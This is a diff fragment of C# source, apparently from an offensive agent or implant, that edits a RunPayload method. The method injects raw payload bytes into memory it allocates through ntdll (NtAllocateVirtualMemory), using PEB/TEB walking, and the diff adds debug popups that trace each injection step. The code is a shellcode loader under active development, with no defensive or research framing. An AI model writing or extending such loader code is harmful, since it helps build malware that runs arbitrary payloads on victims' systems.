@@ -7,14 +7,14 @@ namespace CSharpAgent
     {
         internal static void RunPayload(byte[] bytes)
         {
-            // DIAGNOSTIC popups on every inject step ([inj n]): a native crash in the stub
-            // walk or the payload kills the process WITHOUT unwinding — no managed catch, no
+            // DIAGNOSTIC popups on every inject step ([inj n]): a crash inside a native call or
+            // the payload kills the process WITHOUT unwinding — no managed catch, no
             // [exit] popup — so the LAST caption a vanished run showed names the exact killer.
             // Addresses print as hex (Diag.Hex); the NtAllocateVirtualMemory NTSTATUS is now
             // captured and shown instead of silently discarded.
 
-            // Detect native ARM64 at runtime so the correct execution stub is selected. IntPtr.Size
-            // alone can't separate ARM64 from x64 (both 8), so we also check the system arch.
+            // ARM64 must be told apart from x64 at runtime (IntPtr.Size is 8 for both):
+            // it decides the instruction-cache flush below.
 
             NtdllApi ntdll;
             if(!NtdllApi.TryCreateNtdll(out ntdll))
@@ -27,14 +27,11 @@ namespace CSharpAgent
             SYSTEM_INFO sysInfo = new SYSTEM_INFO();
             k32.GetNativeSystemInfo(ref sysInfo);
             bool isArm64 = sysInfo.wProcessorArchitecture == 12 && IntPtr.Size == 8;
-            IntPtr tebAddress = PebWalker.GetTebAddress();
-          
+
 #if DEBUG
             Diag.Show("[inj 1] arch", (isArm64 ? "ARM64" : IntPtr.Size == 8 ? "x86_64" : "i386") +
-                " — TEB via PebWalker, " + bytes.Length + " payload bytes");
+                " — " + bytes.Length + " payload bytes");
 #endif
-            if (tebAddress == IntPtr.Zero)
-                throw new InvalidOperationException("GetTebAddress failed — no executable memory for the TEB stub");
             IntPtr pMemory = IntPtr.Zero;
             UIntPtr regionSize = (UIntPtr)bytes.Length;
 
